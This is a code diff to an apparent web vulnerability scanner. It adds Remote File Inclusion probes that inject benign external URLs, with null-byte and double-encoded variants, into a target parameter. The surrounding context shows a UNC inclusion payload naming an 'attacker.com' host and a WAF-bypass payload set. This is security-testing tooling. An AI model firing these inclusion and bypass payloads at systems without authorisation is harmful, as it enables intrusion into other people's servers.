@@ -197,6 +197,22 @@ PHP_WRAPPER_PAYLOADS = [
     ("//attacker.com/share/evil.php", "unc_path", None),
 ]
 
+# v7.2: RFI (Remote File Inclusion) payloads
+# These test if allow_url_include is enabled on PHP targets
+RFI_PAYLOADS = [
+    # HTTP-based RFI probes — use benign external URLs to detect inclusion
+    ("http://httpbin.org/robots.txt", "rfi_http", "User-agent"),
+    ("https://httpbin.org/robots.txt", "rfi_https", "User-agent"),
+    ("http://example.com/", "rfi_http", "Example Domain"),
+    # FTP-based RFI
+    ("ftp://anonymous@speedtest.tele2.net/1KB.zip", "rfi_ftp", None),
+    # Null byte truncation (PHP < 5.3.4)
+    ("http://httpbin.org/robots.txt%00.php", "rfi_nullbyte", "User-agent"),
+    ("http://httpbin.org/robots.txt%00.jpg", "rfi_nullbyte", "User-agent"),
+    # Double encoding RFI
+    ("http:%252f%252fhttpbin.org%252frobots.txt", "rfi_double_enc", "User-agent"),
+]
+
 # WAF-specific bypass payloads
 WAF_BYPASS_LFI = {
     "cloudflare": [
@@ -404,9 +420,13 @@ class LFIScanner:
         results = []
 
         # Phase 1: Classic traversal
-        traversal_payloads = LINUX_TRAVERSAL.copy()
-        if os_hint != "linux":
-            traversal_payloads.extend(WINDOWS_TRAVERSAL)
+        # v7.2: OS-aware ordering — test the likely OS first
+        if os_hint == "windows":
+            traversal_payloads = WINDOWS_TRAVERSAL.copy() + LINUX_TRAVERSAL.copy()
+        else:
+            traversal_payloads = LINUX_TRAVERSAL.copy()
+            if os_hint != "linux":
+                traversal_payloads.extend(WINDOWS_TRAVERSAL)
 
         for payload, target_file in traversal_payloads:
             result = await self._test_payload(
@@ -492,6 +512,10 @@ class LFIScanner:
             )
             if log_result:
                 results.append(log_result)
+
+        # Phase 6: v7.2 — RFI (Remote File Inclusion) check
+        rfi_results = await self._test_rfi(url, param, params, session, baseline_len)
+        results.extend(rfi_results)
 
         return results
 
@@ -707,6 +731,53 @@ class LFIScanner:
             logger.debug(f"[LFI] PHP wrapper test error: {e}")
 
         return None
+
+    # ──────────────────────────────────────────────────────────
+    # v7.2: RFI (Remote File Inclusion) detection
+    # ──────────────────────────────────────────────────────────
+
+    async def _test_rfi(
+        self, url: str, param: str, params: Dict,
+        session: aiohttp.ClientSession, baseline_len: int,
+    ) -> List[LFIResult]:
+        """Test for Remote File Inclusion (allow_url_include enabled)."""
+        results = []
+        for payload, rfi_type, indicator in RFI_PAYLOADS:
+            try:
+                test_url = self._inject_param(url, param, params, payload)
+                async with session.get(test_url, ssl=False,
+                                      timeout=aiohttp.ClientTimeout(total=self.timeout),
+                                      allow_redirects=False) as resp:
+                    raw = await resp.content.read(200_000)
+                    body = raw.decode('utf-8', errors='replace')
+                    status = resp.status
+
+                if status >= 400:
+                    continue
+
+                # Check for indicator content from the remote file
+                if indicator and indicator in body:
+                    # Verify it's not in baseline
+                    body_len = len(body)
+                    if abs(body_len - baseline_len) > 50:
+                        results.append(LFIResult(
+                            url=url,
+                            parameter=param,
+                            vulnerable=True,
+                            lfi_type=rfi_type,
+                            payload_used=payload,
+                            evidence=f"Remote content detected: {indicator[:60]}",
+                            file_read=payload,
+                            os_detected="",
+                            confidence=0.90,
+                            severity="critical",
+                        ))
+                        return results
+            except Exception as _exc:
+                logger.debug(f"RFI test: {_exc}")
+                continue
+            await asyncio.sleep(random.uniform(0.05, 0.1))
+        return results
 
     # ──────────────────────────────────────────────────────────
     # Log poisoning detection
